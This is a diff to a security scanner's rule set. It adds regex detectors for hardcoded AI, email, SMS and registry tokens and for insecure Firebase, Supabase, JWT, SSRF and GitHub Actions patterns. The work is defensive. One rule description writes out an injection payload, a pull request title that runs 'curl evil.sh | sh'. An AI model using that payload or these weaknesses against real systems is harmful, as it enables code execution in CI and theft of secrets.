@@ -214,7 +214,7 @@ RULES = [
         id="openai-api-key",
         title="OpenAI API key hardcoded",
         severity="high",
-        pattern=re.compile(r"\bsk-(?!ant-)(?:proj-|svcacct-)?[A-Za-z0-9_\-]{32,}"),
+        pattern=re.compile(r"\bsk-(?!ant-|or-v1-)(?:proj-|svcacct-)?[A-Za-z0-9_\-]{32,}"),
         description=(
             "An OpenAI API key is written directly in your code. Anyone who can see "
             "this file can spend your OpenAI credits."
@@ -678,6 +678,345 @@ RULES = [
         ),
         extensions=JS_PY,
     ),
+    # ------------------------------------------------------------------
+    # Added December 2026: keys and mistakes the first rule set missed.
+    # ------------------------------------------------------------------
+    Rule(
+        id="ai-provider-api-key",
+        title="AI provider API key hardcoded",
+        severity="high",
+        pattern=re.compile(
+            r"\bsk-or-v1-[0-9a-f]{64}\b"          # OpenRouter
+            r"|\bhf_[A-Za-z0-9]{34,}\b"           # Hugging Face
+            r"|\bgsk_[A-Za-z0-9]{48,}\b"          # Groq
+            r"|\bxai-[A-Za-z0-9]{70,}\b"          # xAI
+            r"|\br8_[A-Za-z0-9]{37,}\b"           # Replicate
+            r"|\bpplx-[A-Za-z0-9]{48,}\b"         # Perplexity
+        ),
+        description=(
+            "An API key for an AI model provider (OpenRouter, Hugging Face, Groq, xAI, "
+            "Replicate or Perplexity) is written directly in your code. Anyone who can "
+            "see this file — or your site's source, if it ships to the browser — can "
+            "run models on your account and run up your bill."
+        ),
+        fix_prompt=(
+            "An AI provider API key is hardcoded in {path} on line {line}. Move every "
+            "call that uses it to server-side code that reads the key from an "
+            "environment variable, delete the hardcoded value, and make the frontend "
+            "call that server route instead. Remind me to revoke the key in that "
+            "provider's dashboard and make a new one, because it has been exposed."
+        ),
+        is_secret=True,
+        frontend_boost=True,
+    ),
+    Rule(
+        id="email-sms-api-key",
+        title="Email or SMS service key hardcoded",
+        severity="high",
+        pattern=re.compile(
+            r"\bSG\.[A-Za-z0-9_\-]{22}\.[A-Za-z0-9_\-]{43}\b"   # SendGrid
+            r"|\bSK[0-9a-f]{32}\b"                              # Twilio API key
+        ),
+        description=(
+            "A SendGrid or Twilio key is written in your code. With it, anyone can send "
+            "email or text messages as you — phishing your own users from your own "
+            "domain — and you pay for every message."
+        ),
+        fix_prompt=(
+            "A SendGrid or Twilio key is hardcoded in {path} on line {line}. Move the "
+            "sending code to the server, read the key from an environment variable, and "
+            "delete the hardcoded value. Remind me to revoke the key in the provider's "
+            "dashboard and create a new one, because it has been exposed."
+        ),
+        is_secret=True,
+        frontend_boost=True,
+    ),
+    Rule(
+        id="package-registry-token",
+        title="GitLab or npm token hardcoded",
+        severity="high",
+        pattern=re.compile(r"\bglpat-[A-Za-z0-9_\-]{20,}\b|\bnpm_[A-Za-z0-9]{36}\b"),
+        description=(
+            "A GitLab or npm access token is written in your code. A GitLab token can "
+            "read or change your repositories; an npm token can publish packages in your "
+            "name, which is how malware gets into other people's projects."
+        ),
+        fix_prompt=(
+            "A GitLab or npm token is hardcoded in {path} on line {line}. Remove it, "
+            "read it from an environment variable or the CI's secret store instead, and "
+            "remind me to revoke it (GitLab: User settings > Access tokens; npm: "
+            "npmjs.com > Access Tokens) because it has been exposed."
+        ),
+        is_secret=True,
+    ),
+    Rule(
+        id="chat-webhook-url",
+        title="Slack or Discord webhook URL in code",
+        severity="medium",
+        pattern=re.compile(
+            r"https://hooks\.slack\.com/services/T[A-Z0-9]+/B[A-Z0-9]+/[A-Za-z0-9]{20,}"
+            r"|https://(?:canary\.|ptb\.)?discord(?:app)?\.com/api/webhooks/\d{17,20}/[A-Za-z0-9_\-]{60,}"
+        ),
+        description=(
+            "An incoming-webhook URL for Slack or Discord is written in your code. The "
+            "URL is the password: anyone who has it can post messages into that channel "
+            "as your app, including convincing phishing links."
+        ),
+        fix_prompt=(
+            "A Slack or Discord webhook URL is hardcoded in {path} on line {line}. Move "
+            "it to a server-side environment variable and post to it only from server "
+            "code. Remind me to delete this webhook and create a new one in the "
+            "channel's integration settings, because the old URL has been exposed."
+        ),
+        is_secret=True,
+        frontend_boost=True,
+    ),
+    Rule(
+        id="database-uri-credentials",
+        title="Database connection string with password",
+        severity="high",
+        pattern=re.compile(r"\b(?:mysql|mariadb|redis|rediss|amqps?)://[^:/@\s\"'`]+:[^@\s\"'`]+@[^\s\"'`]+"),
+        description=(
+            "A MySQL, Redis or RabbitMQ connection string with the password inside it "
+            "is written in your code. Anyone who can read the file can connect to that "
+            "server as your app."
+        ),
+        fix_prompt=(
+            "A connection string with an embedded password is in {path} on line {line}. "
+            "Read the whole connection string from an environment variable instead "
+            "(e.g. DATABASE_URL or REDIS_URL) and delete it from the code. Remind me to "
+            "change that password, because it has been exposed."
+        ),
+        is_secret=True,
+    ),
+    Rule(
+        id="firebase-rules-open",
+        title="Firebase security rules let anyone in",
+        severity="critical",
+        pattern=re.compile(
+            r"allow\s+[a-z ,]*\b(?:write|create|update|delete)\b[a-z ,]*:\s*if\s+true\b"
+            r"|allow\s+[a-z ,]*\b(?:read|write)\b[a-z ,]*:\s*if\s+request\.time\s*<\s*timestamp\.date\("
+            r"|[\"']\.write[\"']\s*:\s*(?:true|[\"']true[\"'])"
+        ),
+        description=(
+            "Your Firebase rules let anyone change your data — or they are the 'test "
+            "mode' rules Firebase hands out, which leave the whole database open until a "
+            "date. Your app's Firebase config is public by design, so these rules are "
+            "the only thing standing between a stranger and every record."
+        ),
+        fix_prompt=(
+            "The Firebase security rules in {path} (line {line}) allow anyone to write, "
+            "or are the temporary test-mode rules. Rewrite them so every read and write "
+            "requires a signed-in user (request.auth != null) and each user can only "
+            "touch their own documents (match on request.auth.uid). Show me the new "
+            "rules, then remind me to deploy them with 'firebase deploy --only "
+            "firestore:rules,database,storage' and to test them in the Rules Playground."
+        ),
+        extensions=frozenset({".rules", ".json"}),
+    ),
+    Rule(
+        id="supabase-rls-disabled",
+        title="Row Level Security turned off on a Supabase table",
+        severity="high",
+        pattern=re.compile(r"(?i)\bdisable\s+row\s+level\s+security\b"),
+        description=(
+            "A SQL migration turns Row Level Security OFF for a table. With RLS off, the "
+            "anon key that ships in every Supabase frontend can read and change every "
+            "row of that table."
+        ),
+        fix_prompt=(
+            "A migration in {path} (line {line}) disables Row Level Security. Write a new "
+            "migration that enables RLS on that table again and adds policies so each "
+            "signed-in user can only read and change their own rows (auth.uid() = "
+            "user_id). Show me the migration before applying it."
+        ),
+        extensions=frozenset({".sql"}),
+    ),
+    Rule(
+        id="unsafe-deserialization",
+        title="Unsafe deserialization",
+        severity="medium",
+        pattern=re.compile(
+            r"\bpickle\.loads\("
+            r"|\byaml\.load\((?![^\n]*Loader\s*=\s*(?:yaml\.)?C?SafeLoader)"
+            r"|\byaml\.unsafe_load\("
+            r"|\bmarshal\.loads\("
+        ),
+        description=(
+            "pickle, marshal and yaml.load can run code hidden inside the data they "
+            "read. If that data can come from a user, a file upload or a cache someone "
+            "else can write to, it is a way to run code on your server."
+        ),
+        fix_prompt=(
+            "{path} line {line} deserializes data with pickle, marshal or yaml.load. "
+            "Switch to a format that can't carry code — json for data, yaml.safe_load "
+            "for YAML — and confirm the input never comes from a user or another system "
+            "I don't control."
+        ),
+        extensions=PY,
+    ),
+    Rule(
+        id="jwt-verification-disabled",
+        title="JWT accepted without checking its signature",
+        severity="high",
+        pattern=re.compile(
+            r"[\"']verify_signature[\"']\s*:\s*False"
+            r"|algorithms\s*[=:]\s*\[\s*[\"']none[\"']"
+            r"|ignoreExpiration\s*:\s*true"
+        ),
+        description=(
+            "This code accepts login tokens without fully checking them: either the "
+            "signature isn't verified, the 'none' algorithm is allowed, or expiry is "
+            "ignored. Anyone can then write their own token and be whoever they like."
+        ),
+        fix_prompt=(
+            "{path} line {line} decodes a JWT without full verification. Verify the "
+            "signature with the real secret or public key, allow only the algorithm I "
+            "actually sign with (e.g. HS256 or RS256, never 'none'), and keep expiry "
+            "checks on."
+        ),
+        extensions=JS_PY,
+    ),
+    Rule(
+        id="ssrf-user-url",
+        title="Server fetches a URL the user chose",
+        severity="medium",
+        pattern=re.compile(
+            r"\b(?:fetch|axios(?:\.(?:get|post|put|request))?|got|requests\.(?:get|post|put|request)"
+            r"|httpx\.(?:get|post)|urlopen)\(\s*"
+            r"(?:req\.(?:query|body|params)\b|request\.(?:args|form|json|GET|POST)\b"
+            r"|searchParams\.get\()"
+        ),
+        description=(
+            "The server fetches a URL that comes straight from the request. An attacker "
+            "can point it at your internal services or your cloud provider's metadata "
+            "address (which hands out credentials) and have your server read them back."
+        ),
+        fix_prompt=(
+            "{path} line {line} fetches a URL taken from the request. Only allow URLs on "
+            "an explicit list of hosts I expect, require https, and refuse private, "
+            "loopback and link-local addresses (including 169.254.169.254) after "
+            "resolving the hostname."
+        ),
+        extensions=JS_PY,
+    ),
+    Rule(
+        id="open-redirect",
+        title="Redirect to a URL the user chose",
+        severity="medium",
+        pattern=re.compile(
+            r"\b(?:res\.redirect|NextResponse\.redirect|redirect)\(\s*"
+            r"(?:req\.(?:query|body|params)\b|request\.args\b|searchParams\.get\()"
+        ),
+        description=(
+            "The app redirects to wherever a request parameter says. Phishers use this "
+            "to send people a link on your trusted domain that lands them on a fake "
+            "login page."
+        ),
+        fix_prompt=(
+            "{path} line {line} redirects to a URL taken from the request. Only allow "
+            "relative paths on my own site (starting with a single '/'), or an explicit "
+            "list of allowed destinations, and fall back to the home page otherwise."
+        ),
+        extensions=JS_PY,
+    ),
+    Rule(
+        id="nosql-injection",
+        title="Database query built straight from the request",
+        severity="medium",
+        pattern=re.compile(
+            r"\.(?:find|findOne|updateOne|updateMany|deleteOne|deleteMany|findOneAndUpdate)\(\s*"
+            r"req\.(?:body|query)\s*[,)]"
+        ),
+        description=(
+            "A MongoDB-style query is the request body itself. Someone can send an "
+            "operator such as $ne or $gt instead of a value and match records they "
+            "shouldn't — including logging in without the password."
+        ),
+        fix_prompt=(
+            "{path} line {line} passes the request body or query straight into a "
+            "database query. Build the filter from named fields I expect, check each is "
+            "a plain string or number (reject objects), and use a schema validator such "
+            "as zod for the request."
+        ),
+        extensions=JS,
+    ),
+    Rule(
+        id="path-traversal",
+        title="File path taken from the request",
+        severity="medium",
+        pattern=re.compile(
+            r"\b(?:readFile(?:Sync)?|createReadStream|sendFile|send_file|path\.join|os\.path\.join)\([^)\n]*"
+            r"(?:req\.(?:query|params|body)\b|request\.args\b)"
+        ),
+        description=(
+            "A file is read or sent using a name that comes from the request. With "
+            "'../' in it, someone can read files outside the folder you meant — your "
+            ".env, your source, the server's own files."
+        ),
+        fix_prompt=(
+            "{path} line {line} builds a file path from request input. Look the file up "
+            "by an id in a list I control, or strip it to a bare filename, resolve the "
+            "full path and refuse anything that isn't inside the intended folder."
+        ),
+        extensions=JS_PY,
+    ),
+    Rule(
+        id="insecure-random-secret",
+        title="Guessable random number used for a secret",
+        severity="medium",
+        pattern=re.compile(
+            r"(?i:token|secret|password|passcode|otp|api_?key|nonce|reset_?code|invite_?code)"
+            r"[^\n]{0,60}(?:Math\.random\(\)|\brandom\.(?:random|randint|choice|choices)\()"
+        ),
+        description=(
+            "A token, password or code is made with Math.random() or Python's random "
+            "module. Those are predictable: someone who sees a few values can work out "
+            "the next ones."
+        ),
+        fix_prompt=(
+            "{path} line {line} makes a secret value with a non-cryptographic random "
+            "generator. Use crypto.randomUUID() or crypto.getRandomValues() in "
+            "JavaScript, or the secrets module (secrets.token_urlsafe) in Python."
+        ),
+        extensions=JS_PY,
+    ),
+    Rule(
+        id="weak-password-hash",
+        title="Passwords hashed with MD5 or SHA-1",
+        severity="high",
+        pattern=re.compile(
+            r"(?i)(?:\bmd5|\bsha1|createHash\(\s*[\"'](?:md5|sha1)[\"']\s*\))[^\n]{0,40}pass(?:word|wd)?\b"
+        ),
+        description=(
+            "Passwords are hashed with MD5 or SHA-1, which are built to be fast. If your "
+            "database leaks, most of those passwords can be recovered in hours."
+        ),
+        fix_prompt=(
+            "{path} line {line} hashes a password with MD5 or SHA-1. Switch to a "
+            "password hash: bcrypt or argon2 (argon2-cffi / bcrypt in Python, bcrypt "
+            "or argon2 in Node), and re-hash each user's password the next time they "
+            "sign in."
+        ),
+        extensions=JS_PY,
+    ),
+    Rule(
+        id="cookie-flags-weakened",
+        title="Session cookie protections turned off",
+        severity="low",
+        pattern=re.compile(r"\bhttpOnly\s*:\s*false\b|SESSION_COOKIE_(?:SECURE|HTTPONLY)\s*=\s*False"),
+        description=(
+            "A cookie is set with HttpOnly or Secure turned off. Without HttpOnly any "
+            "script on the page — including injected ones — can read the session; "
+            "without Secure it can travel over plain HTTP."
+        ),
+        fix_prompt=(
+            "{path} line {line} turns off HttpOnly or Secure on a cookie. Set httpOnly: "
+            "true and secure: true (SameSite=Lax or Strict) for session cookies, keeping "
+            "them off only for local development if I need that."
+        ),
+        extensions=JS_PY,
+    ),
 ]
 
 # Repo-level finding produced by the scanner, not by a regex.
@@ -705,5 +1044,145 @@ ENV_NOT_IGNORED = Rule(
 # reason about the full rule set — the client manifest, the writeup filler —
 # reads this, so a new programmatic rule can't be added to one list and
 # forgotten in another.
+# ----------------------------------------------------------------------
+# File-level and repo-level rules (December 2026). Each needs more than one
+# line to decide, so the scanner produces them from filechecks.py; the
+# patterns they use live here, in the one file the self-scan skips.
+# ----------------------------------------------------------------------
+_NEVER = re.compile(r"(?!x)x")
+
+STRIPE_WEBHOOK_UNVERIFIED = Rule(
+    id="stripe-webhook-unverified",
+    title="Stripe webhook doesn't check the signature",
+    severity="high",
+    pattern=_NEVER,
+    description=(
+        "This file handles Stripe webhook events, but nothing in it checks Stripe's "
+        "signature. Anyone can post a fake 'payment succeeded' event to that URL and "
+        "your app will believe it — free upgrades, unpaid orders marked paid. (If the "
+        "check lives in another file, add a vibecheck-ignore comment here.)"
+    ),
+    fix_prompt=(
+        "The Stripe webhook handler in {path} (around line {line}) doesn't verify the "
+        "Stripe-Signature header. Read the RAW request body, call "
+        "stripe.webhooks.constructEvent (Node) or stripe.Webhook.construct_event "
+        "(Python) with the signing secret from an environment variable named "
+        "STRIPE_WEBHOOK_SECRET, and answer 400 when it throws. Only then act on the "
+        "event."
+    ),
+)
+
+SUPABASE_POLICY_OPEN_WRITE = Rule(
+    id="supabase-policy-open-write",
+    title="Supabase policy lets anyone change data",
+    severity="high",
+    pattern=_NEVER,
+    description=(
+        "A Row Level Security policy allows inserts, updates or deletes for "
+        "everyone: its condition is simply 'true'. RLS is on, but this policy opens "
+        "the door again for anyone holding the public anon key."
+    ),
+    fix_prompt=(
+        "The policy in {path} (line {line}) uses 'true' as the condition for writing. "
+        "Change it so only the owner can write, e.g. using (auth.uid() = user_id) and "
+        "with check (auth.uid() = user_id), and limit it to the authenticated role. "
+        "Show me the migration before applying it."
+    ),
+)
+
+SUPABASE_TABLE_WITHOUT_RLS = Rule(
+    id="supabase-table-without-rls",
+    title="Supabase table created without Row Level Security",
+    severity="high",
+    pattern=_NEVER,
+    description=(
+        "A table in your Supabase migrations is created in the public schema, and no "
+        "migration turns Row Level Security on for it. Supabase exposes public tables "
+        "through its API, so the anon key in your frontend can read and write every "
+        "row."
+    ),
+    fix_prompt=(
+        "The table created in {path} (line {line}) never gets Row Level Security. "
+        "Write a migration that runs 'alter table ... enable row level security' for "
+        "it and adds policies so signed-in users can only reach their own rows. Then "
+        "check every other table in supabase/migrations the same way."
+    ),
+)
+
+GHA_PR_TARGET_CHECKOUT = Rule(
+    id="gha-pr-target-checkout",
+    title="Workflow runs a stranger's pull request with your secrets",
+    severity="high",
+    pattern=_NEVER,
+    description=(
+        "This GitHub Actions workflow runs on pull_request_target — which has your "
+        "repository's secrets and write access — and checks out the pull request's "
+        "own code. Anyone who opens a pull request can make it run their code with "
+        "your secrets."
+    ),
+    fix_prompt=(
+        "The workflow {path} uses pull_request_target and checks out the pull "
+        "request's head (line {line}). Switch it to the plain pull_request trigger, or "
+        "keep pull_request_target but never check out or run the pull request's code "
+        "in it; set 'permissions:' to the least it needs."
+    ),
+)
+
+GHA_SCRIPT_INJECTION = Rule(
+    id="gha-script-injection",
+    title="Workflow runs text a stranger wrote",
+    severity="high",
+    pattern=_NEVER,
+    description=(
+        "A run: step pastes an issue or pull request title, body, comment or branch "
+        "name straight into a shell script. Anyone can write a title like "
+        "'\"; curl evil.sh | sh #' and run commands in your CI, with its secrets."
+    ),
+    fix_prompt=(
+        "In {path} line {line}, a run: step uses a ${{{{ github.event... }}}} value that "
+        "a stranger controls. Pass it through an environment variable instead (env: "
+        "TITLE: ${{{{ github.event.issue.title }}}}) and use \"$TITLE\" in the script, "
+        "quoted."
+    ),
+)
+
+FILE_LEVEL_RULES = [STRIPE_WEBHOOK_UNVERIFIED, SUPABASE_POLICY_OPEN_WRITE, SUPABASE_TABLE_WITHOUT_RLS,
+                    GHA_PR_TARGET_CHECKOUT, GHA_SCRIPT_INJECTION]
+
+# What filechecks.py looks for.
+STRIPE_EVENT_RE = re.compile(
+    r"[\"'](?:checkout\.session\.completed|payment_intent\.succeeded|invoice\.(?:paid|payment_succeeded)"
+    r"|customer\.subscription\.(?:created|updated|deleted))[\"']"
+)
+STRIPE_VERIFY_RE = re.compile(
+    r"constructEvent|construct_event|constructEventAsync|verifyHeader|verify_header"
+    r"|stripe-signature|Stripe-Signature|STRIPE_WEBHOOK_SECRET|webhookSecret|webhook_secret|endpointSecret|endpoint_secret",
+)
+SQL_STATEMENT_SPLIT_RE = re.compile(r";")
+POLICY_OPEN_WRITE_RE = re.compile(
+    r"(?is)\bcreate\s+policy\b.*?\bfor\s+(?:all|insert|update|delete)\b.*?\b(?:using|with\s+check)\s*\(\s*true\s*\)"
+)
+POLICY_SERVICE_ROLE_RE = re.compile(r"(?i)\bto\s+service_role\b")
+CREATE_TABLE_RE = re.compile(
+    r"(?i)\bcreate\s+table\s+(?:if\s+not\s+exists\s+)?(?:(\"?[A-Za-z_][\w]*\"?)\.)?(\"?[A-Za-z_][\w]*\"?)"
+)
+ENABLE_RLS_RE = re.compile(
+    r"(?i)\balter\s+table\s+(?:if\s+exists\s+)?(?:only\s+)?(?:(\"?[A-Za-z_][\w]*\"?)\.)?(\"?[A-Za-z_][\w]*\"?)\s+enable\s+row\s+level\s+security"
+)
+GHA_PR_TARGET_RE = re.compile(r"\bpull_request_target\b")
+GHA_HEAD_CHECKOUT_RE = re.compile(
+    r"^\s*(?:ref|repository)\s*:\s*[\"']?\$\{\{\s*github\.(?:event\.pull_request\.head\.(?:sha|ref|repo\.full_name)|head_ref)\s*\}\}"
+    r"|\bgit\s+(?:fetch|checkout)\b[^\n]*(?:\$\{\{\s*github\.(?:event\.pull_request\.head\.(?:sha|ref)|head_ref)\s*\}\}|refs/pull/)",
+    re.MULTILINE,
+)
+GHA_UNTRUSTED_EXPR_RE = re.compile(
+    r"\$\{\{\s*github\.event\.(?:issue\.(?:title|body)|pull_request\.(?:title|body|head\.ref|head\.label)"
+    r"|comment\.body|review\.body|review_comment\.body|head_commit\.(?:message|author\.name|author\.email)"
+    r"|discussion\.(?:title|body)|pages\.[^}]*page_name|commits\.[^}]*message)\s*\}\}"
+    r"|\$\{\{\s*github\.head_ref\s*\}\}"
+)
+GHA_RUN_RE = re.compile(r"^(\s*)(?:-\s+)?run:\s*(.*)$")
+
+
 ALL_RULES = RULES + [SUPABASE_SERVICE_ROLE, SUPABASE_ANON_INFO, ENV_NOT_IGNORED,
-                     INNERHTML_UNTRUSTED]
+                     INNERHTML_UNTRUSTED] + FILE_LEVEL_RULES
